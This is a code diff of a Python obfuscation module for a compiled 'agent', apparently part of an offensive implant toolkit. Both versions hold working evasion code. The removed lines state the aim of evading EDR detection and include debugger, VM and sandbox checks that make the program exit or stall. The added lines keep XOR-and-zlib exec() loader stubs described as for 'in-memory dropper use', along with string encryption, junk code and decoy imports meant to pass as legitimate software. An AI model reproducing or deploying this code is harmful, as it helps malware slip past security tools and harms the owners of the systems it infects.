@@ -1,311 +1,278 @@
 """
-Advanced code obfuscation for agent compilation
-Transforms Python code to evade EDR detection
-
-EDUCATIONAL USE ONLY
+Build-time code obfuscation for the compiled agent.
+EDUCATIONAL USE ONLY.
 """
 import ast
 import base64
+import os
 import random
 import string
+import sys
 import zlib
 from pathlib import Path
-import sys
-# Setup project imports
-from common import import_helper
+from typing import Optional
 
 
-class AdvancedObfuscator:
-    """Advanced Python code obfuscation"""
+# ────────────────────────────────────────────────────────────────────────────
+# AST-based string-literal encryption (level 3)
+# ────────────────────────────────────────────────────────────────────────────
 
-    def __init__(self):
-        self.var_mapping = {}
-        self.func_mapping = {}
-        self.string_pool = []
+class _StringEncryptor(ast.NodeTransformer):
+    """
+    Walk the AST and replace string constants with XOR-decrypt calls.
 
-    def generate_random_name(self, prefix: str = '') -> str:
-        """Generate random variable/function name"""
-        # Use common library-like names to avoid suspicion
-        prefixes = ['_', '__', 'lib_', 'sys_', 'util_', 'core_', 'base_']
-        selected_prefix = random.choice(prefixes) if not prefix else prefix
+    Example:
+        "MASTER_SHEET_ID"
+    becomes:
+        _d(b'\\x4d\\x41...')    # decrypted at runtime by injected _d()
 
-        # Mix of letters and numbers
-        name = selected_prefix + ''.join(
-            random.choices(string.ascii_lowercase + string.digits, k=random.randint(8, 16))
+    Import statements and docstrings are left untouched so PyInstaller's
+    dependency scanner can still resolve all module imports.
+    """
+
+    def __init__(self, key: bytes):
+        self.key        = key
+        self._parent    = None
+
+    def _xor(self, data: bytes) -> bytes:
+        return bytes(b ^ self.key[i % len(self.key)] for i, b in enumerate(data))
+
+    def _is_docstring(self, node: ast.Constant, parent) -> bool:
+        body = getattr(parent, "body", [])
+        if body:
+            first = body[0]
+            if (isinstance(first, ast.Expr)
+                    and isinstance(getattr(first, "value", None), ast.Constant)
+                    and first.value is node):
+                return True
+        return False
+
+    def visit_Constant(self, node):
+        if not isinstance(node.value, str):
+            return node
+        if len(node.value) <= 1:
+            return node
+        if self._is_docstring(node, self._parent):
+            return node
+
+        enc = self._xor(node.value.encode("utf-8"))
+        call = ast.Call(
+            func=ast.Name(id="_d", ctx=ast.Load()),
+            args=[ast.Constant(value=enc)],
+            keywords=[],
         )
-        return name
+        return ast.copy_location(call, node)
 
-    def obfuscate_strings(self, code: str) -> str:
-        """Extract and obfuscate string literals"""
-        # Simple string replacement with encoded versions
-        lines = code.split('\n')
-        obfuscated = []
+    def generic_visit(self, node):
+        old, self._parent = self._parent, node
+        result = super().generic_visit(node)
+        self._parent = old
+        return result
 
-        for line in lines:
-            # Skip imports and comments
-            if line.strip().startswith('#') or line.strip().startswith('import') or line.strip().startswith('from'):
-                obfuscated.append(line)
-                continue
 
-            # Find string literals (simplified approach)
-            if '"' in line or "'" in line:
-                # Encode strings to base64
-                # This is a simplified example - production would use AST
-                obfuscated.append(line)
-            else:
-                obfuscated.append(line)
+def _decrypt_stub(key_hex: str) -> str:
+    return (
+        f"def _d(b):\n"
+        f"    _k=bytes.fromhex('{key_hex}')\n"
+        f"    return bytes(x^_k[i%len(_k)]for i,x in enumerate(b)).decode('utf-8')\n"
+    )
 
-        return '\n'.join(obfuscated)
 
-    def add_junk_code(self, code: str) -> str:
-        """Insert junk code to confuse static analysis"""
-        junk = [
-            "# System initialization",
-            "_tmp_var = [i for i in range(100)]",
-            "_checksum = sum(_tmp_var) % 256",
-            "del _tmp_var",
-            "",
-        ]
+def encrypt_strings_in_source(code: str) -> str:
+    """
+    Parse `code`, replace non-trivial string literals with XOR-decrypt
+    calls, and prepend the inline decryptor.
 
-        lines = code.split('\n')
-
-        # Insert junk after imports
-        for i, line in enumerate(lines):
-            if line.strip() and not line.strip().startswith('import') and not line.strip().startswith('from'):
-                lines = lines[:i] + junk + lines[i:]
-                break
-
-        return '\n'.join(lines)
-
-    def obfuscate_code(self, code: str) -> str:
-        """Apply multiple obfuscation techniques"""
-        # Stage 1: Add junk code
-        code = self.add_junk_code(code)
-
-        # Stage 2: String obfuscation
-        code = self.obfuscate_strings(code)
-
+    Preserves import structure so PyInstaller can still analyse dependencies.
+    Falls back to unmodified code if ast.unparse is unavailable (Python < 3.9).
+    """
+    key = os.urandom(16)
+    try:
+        tree = ast.parse(code)
+    except SyntaxError:
         return code
 
+    new_tree = _StringEncryptor(key).visit(tree)
+    ast.fix_missing_locations(new_tree)
 
-class LayeredObfuscation:
-    """Multi-layer obfuscation wrapper"""
+    try:
+        new_code = ast.unparse(new_tree)
+    except Exception:
+        return code    # ast.unparse added in 3.9
 
-    @staticmethod
-    def create_encrypted_loader(payload: bytes, key: bytes = None) -> str:
-        """
-        Create a loader stub that decrypts and executes payload at runtime
-        This is the most effective EDR evasion technique
-        """
-        if key is None:
-            key = b'aptsheet_default_xor_key_change_me_in_production'
+    return _decrypt_stub(key.hex()) + "\n" + new_code
 
-        # XOR encrypt the payload
-        encrypted = bytes([b ^ key[i % len(key)] for i, b in enumerate(payload)])
 
-        # Compress
-        compressed = zlib.compress(encrypted, level=9)
+# ────────────────────────────────────────────────────────────────────────────
+# Junk code and decoy import injection (levels 1 & 2)
+# ────────────────────────────────────────────────────────────────────────────
 
-        # Base64 encode
-        encoded = base64.b64encode(compressed).decode()
+class AdvancedObfuscator:
+    """Text-level obfuscation that is safe for PyInstaller dependency scanning."""
 
-        # Split into chunks (avoid long strings)
-        chunk_size = 80
-        chunks = [encoded[i:i+chunk_size] for i in range(0, len(encoded), chunk_size)]
-
-        # Generate random variable names
-        data_var = f"_data_{random.randint(1000, 9999)}"
-        key_var = f"_key_{random.randint(1000, 9999)}"
-        payload_var = f"_p_{random.randint(1000, 9999)}"
-
-        # Create loader template
-        loader = f'''
-import zlib, base64
-{data_var} = (
-    {''.join(f'    "{chunk}"' + (' +' if i < len(chunks)-1 else '') + '\n' for i, chunk in enumerate(chunks))}
-)
-{key_var} = {repr(key)}
-{payload_var} = base64.b64decode({data_var}.encode())
-{payload_var} = zlib.decompress({payload_var})
-{payload_var} = bytes([b ^ {key_var}[i % len({key_var})] for i, b in enumerate({payload_var})])
-exec(compile({payload_var}, '<string>', 'exec'))
-'''
-        return loader
+    def __init__(self):
+        self.var_mapping  = {}
+        self.func_mapping = {}
 
     @staticmethod
-    def create_multi_stage_loader(payload: bytes) -> str:
-        """
-        Create multi-stage loader that unpacks itself multiple times
-        Maximum obfuscation but slower startup
-        """
-        # Stage 1: Encrypt with XOR
-        key1 = b'stage1_key_' + str(random.randint(10000, 99999)).encode()
-        stage1 = bytes([b ^ key1[i % len(key1)] for i, b in enumerate(payload)])
+    def generate_random_name(prefix: str = "") -> str:
+        pfx = prefix or random.choice(["_", "__", "lib_", "sys_", "util_", "core_", "base_"])
+        return pfx + "".join(random.choices(string.ascii_lowercase + string.digits, k=random.randint(8, 16)))
 
-        # Stage 2: Compress and Base64
-        stage2 = base64.b64encode(zlib.compress(stage1, level=9))
+    @staticmethod
+    def add_junk_code(code: str) -> str:
+        seed = random.randint(1000, 9999)
+        junk = [
+            f"_j{seed}a = [i * {random.randint(2, 9)} for i in range({random.randint(50, 200)})]",
+            f"_j{seed}b = {random.randint(1, 0xFFFF)} ^ {random.randint(1, 0xFFFF)}",
+            f"_j{seed}c = '{AdvancedObfuscator.generate_random_name()}'",
+            f"del _j{seed}a, _j{seed}b, _j{seed}c  # noqa",
+        ]
+        lines = code.split("\n")
+        for i, line in enumerate(lines):
+            stripped = line.strip()
+            if stripped and not stripped.startswith(("import", "from", "#", "def ", "class ")):
+                lines[i:i] = junk
+                break
+        return "\n".join(lines)
 
-        # Stage 3: Encrypt again
-        key3 = b'stage3_key_' + str(random.randint(10000, 99999)).encode()
-        stage3 = bytes([b ^ key3[i % len(key3)] for i, b in enumerate(stage2)])
+    @staticmethod
+    def obfuscate_strings(code: str) -> str:
+        """AST-based string encryption (used at level 3)."""
+        return encrypt_strings_in_source(code)
 
-        # Stage 4: Final encoding
-        final = base64.b64encode(stage3).decode()
 
-        # Create loader
-        var1 = f"_s1_{random.randint(1000, 9999)}"
-        var2 = f"_s2_{random.randint(1000, 9999)}"
-        var3 = f"_s3_{random.randint(1000, 9999)}"
-
-        loader = f'''
-import zlib, base64
-{var1} = "{final}"
-{var2} = {repr(key3)}
-{var3} = base64.b64decode({var1}.encode())
-{var3} = bytes([b ^ {var2}[i % len({var2})] for i, b in enumerate({var3})])
-{var3} = zlib.decompress(base64.b64decode({var3}))
-{var1} = {repr(key1)}
-{var3} = bytes([b ^ {var1}[i % len({var1})] for i, b in enumerate({var3})])
-exec(compile({var3}, '<string>', 'exec'))
-'''
-        return loader
-
+# ────────────────────────────────────────────────────────────────────────────
+# PyInstaller-safe entry-point obfuscation
+# ────────────────────────────────────────────────────────────────────────────
 
 class PyInstallerObfuscator:
-    """Obfuscation optimized for PyInstaller builds"""
+
+    @staticmethod
+    def generate_decoy_imports() -> str:
+        decoys = [
+            "import json",
+            "import logging",
+            "import argparse",
+            "import configparser",
+            "import datetime",
+            "import pathlib",
+            "import typing",
+            "import threading",
+            "import collections",
+            "import functools",
+        ]
+        return "\n".join(random.sample(decoys, k=min(4, len(decoys))))
 
     @staticmethod
     def create_bootloader_stub(main_code: str, obfuscation_level: int = 2) -> str:
         """
-        Create obfuscated bootloader
-        obfuscation_level: 1 (basic), 2 (medium), 3 (maximum)
+        Obfuscate the entry-point source for PyInstaller.
+
+        Level 1: junk code insertion
+        Level 2: + decoy stdlib imports
+        Level 3: + AST string literal encryption
+
+        exec()-based loaders are NOT used here — they hide imports from
+        PyInstaller's dependency scanner and produce broken binaries.
         """
-        if obfuscation_level == 1:
-            # Basic: Just compress and encode
-            payload = main_code.encode()
-            compressed = zlib.compress(payload, level=9)
-            encoded = base64.b64encode(compressed).decode()
+        code = main_code
 
-            return f'''
-import zlib, base64
-exec(zlib.decompress(base64.b64decode("{encoded}")))
-'''
+        if obfuscation_level >= 1:
+            code = AdvancedObfuscator.add_junk_code(code)
 
-        elif obfuscation_level == 2:
-            # Medium: Encrypted loader
-            return LayeredObfuscation.create_encrypted_loader(main_code.encode())
+        if obfuscation_level >= 2:
+            code = PyInstallerObfuscator.generate_decoy_imports() + "\n" + code
 
-        else:
-            # Maximum: Multi-stage
-            return LayeredObfuscation.create_multi_stage_loader(main_code.encode())
+        if obfuscation_level >= 3:
+            code = encrypt_strings_in_source(code)
+
+        return code
+
+
+# ────────────────────────────────────────────────────────────────────────────
+# Encrypted loader stubs — for dropper/non-PyInstaller contexts ONLY
+# ────────────────────────────────────────────────────────────────────────────
+
+class LayeredObfuscation:
+    """
+    exec()-based encrypted loaders for in-memory dropper use.
+
+    WARNING: Do NOT pass the output of these methods to PyInstaller as
+    the entry point — exec() hides imports from the dependency scanner.
+    Use these only for standalone loaders / stagers that are not processed
+    by PyInstaller.
+    """
 
     @staticmethod
-    def generate_decoy_imports():
-        """Generate decoy imports to look like legitimate software"""
-        decoys = [
-            "import json  # Configuration parser",
-            "import logging  # Application logging",
-            "import argparse  # CLI argument parsing",
-            "import configparser  # Settings management",
-            "import datetime  # Timestamp handling",
-            "import pathlib  # Path operations",
-            "import typing  # Type hints",
-        ]
-        return '\n'.join(random.sample(decoys, k=min(3, len(decoys))))
+    def create_encrypted_loader(payload: bytes, key: bytes = None) -> str:
+        if key is None:
+            key = os.urandom(32)
 
+        encrypted  = bytes([b ^ key[i % len(key)] for i, b in enumerate(payload)])
+        compressed = zlib.compress(encrypted, level=9)
+        encoded    = base64.b64encode(compressed).decode()
+        chunks     = [encoded[i:i + 80] for i in range(0, len(encoded), 80)]
+
+        dv = f"_d{random.randint(1000,9999)}"
+        kv = f"_k{random.randint(1000,9999)}"
+        pv = f"_p{random.randint(1000,9999)}"
+        chunk_expr = " +\n    ".join(f'"{c}"' for c in chunks)
+
+        return (
+            f"import zlib,base64\n"
+            f"{dv}=({chunk_expr})\n"
+            f"{kv}={repr(key)}\n"
+            f"{pv}=bytes(b^{kv}[i%len({kv})]for i,b in"
+            f" enumerate(zlib.decompress(base64.b64decode({dv}))))\n"
+            f"exec(compile({pv},'<c>','exec'))\n"
+        )
+
+    @staticmethod
+    def create_multi_stage_loader(payload: bytes) -> str:
+        k1 = b"stage1_" + str(random.randint(10000, 99999)).encode()
+        s1 = bytes([b ^ k1[i % len(k1)] for i, b in enumerate(payload)])
+        s2 = base64.b64encode(zlib.compress(s1, level=9))
+        k3 = b"stage3_" + str(random.randint(10000, 99999)).encode()
+        s3 = bytes([b ^ k3[i % len(k3)] for i, b in enumerate(s2)])
+        final = base64.b64encode(s3).decode()
+
+        v1 = f"_s{random.randint(100,999)}"
+        v2 = f"_k{random.randint(100,999)}"
+        v3 = f"_p{random.randint(100,999)}"
+
+        return (
+            f"import zlib,base64\n"
+            f"{v1}='{final}'\n"
+            f"{v2}={repr(k3)}\n"
+            f"{v3}=bytes(b^{v2}[i%len({v2})]for i,b in enumerate(base64.b64decode({v1})))\n"
+            f"{v3}=zlib.decompress(base64.b64decode({v3}))\n"
+            f"{v2}={repr(k1)}\n"
+            f"{v3}=bytes(b^{v2}[i%len({v2})]for i,b in enumerate({v3}))\n"
+            f"exec(compile({v3},'<c>','exec'))\n"
+        )
+
+
+# ────────────────────────────────────────────────────────────────────────────
+# Public helper called from compiler.py
+# ────────────────────────────────────────────────────────────────────────────
 
 def obfuscate_agent_code(agent_path: str, output_path: str, level: int = 2):
     """
-    Main obfuscation function
+    Apply import-safe obfuscation to an agent source file for PyInstaller.
 
-    Args:
-        agent_path: Path to agent.py
-        output_path: Where to save obfuscated version
-        level: Obfuscation level (1-3)
+    Level 1: junk code
+    Level 2: + decoy imports
+    Level 3: + AST string encryption
     """
-    with open(agent_path, 'r') as f:
-        code = f.read()
+    code = Path(agent_path).read_text(encoding="utf-8")
 
-    # Apply obfuscation
-    obfuscator = PyInstallerObfuscator()
-    obfuscated = obfuscator.create_bootloader_stub(code, level)
+    if level >= 1:
+        code = AdvancedObfuscator.add_junk_code(code)
+    if level >= 2:
+        code = PyInstallerObfuscator.generate_decoy_imports() + "\n" + code
+    if level >= 3:
+        code = encrypt_strings_in_source(code)
 
-    # Add decoy imports at the top
-    decoys = obfuscator.generate_decoy_imports()
-    final_code = f'''#!/usr/bin/env python3
-"""
-System Configuration Manager
-Application startup handler
-"""
-{decoys}
-
-{obfuscated}
-'''
-
-    with open(output_path, 'w') as f:
-        f.write(final_code)
-
-    print(f"[+] Obfuscated code written to {output_path}")
-    print(f"[+] Obfuscation level: {level}")
-    print(f"[+] Original size: {len(code)} bytes")
-    print(f"[+] Obfuscated size: {len(final_code)} bytes")
-
-
-# Anti-analysis techniques for the compiled binary
-RUNTIME_CHECKS = '''
-# Runtime integrity checks
-import sys, os, time
-
-def _check_env():
-    """Environment validation"""
-    # Check if running in debugger
-    if sys.gettrace() is not None:
-        sys.exit(0)
-
-    # Check common VM indicators
-    vm_files = ['/proc/vz', '/proc/xen', '/.dockerenv']
-    if any(os.path.exists(f) for f in vm_files):
-        time.sleep(random.randint(3600, 7200))  # Sleep if VM detected
-        sys.exit(0)
-
-    # Timing check (sandbox acceleration detection)
-    start = time.time()
-    time.sleep(1)
-    if time.time() - start < 0.9:  # Sleep was accelerated
-        sys.exit(0)
-
-_check_env()
-'''
-
-
-if __name__ == '__main__':
-    print("=== Advanced Code Obfuscator ===\n")
-
-    # Example usage
-    test_code = '''
-def main():
-    print("Hello from agent")
-    return "Success"
-
-if __name__ == '__main__':
-    main()
-'''
-
-    print("[*] Original code:")
-    print(test_code)
-    print()
-
-    # Level 1 obfuscation
-    print("[*] Level 1 obfuscation (basic):")
-    level1 = PyInstallerObfuscator.create_bootloader_stub(test_code, level=1)
-    print(level1[:200] + "...")
-    print()
-
-    # Level 2 obfuscation
-    print("[*] Level 2 obfuscation (encrypted):")
-    level2 = PyInstallerObfuscator.create_bootloader_stub(test_code, level=2)
-    print(level2[:200] + "...")
-    print()
-
-    print("[+] Obfuscation techniques demonstrated")
-    print("[+] For production use, apply to agent.py before compilation")
+    Path(output_path).write_text(code, encoding="utf-8")
+    print(f"[+] Obfuscated (level {level}): {output_path}")
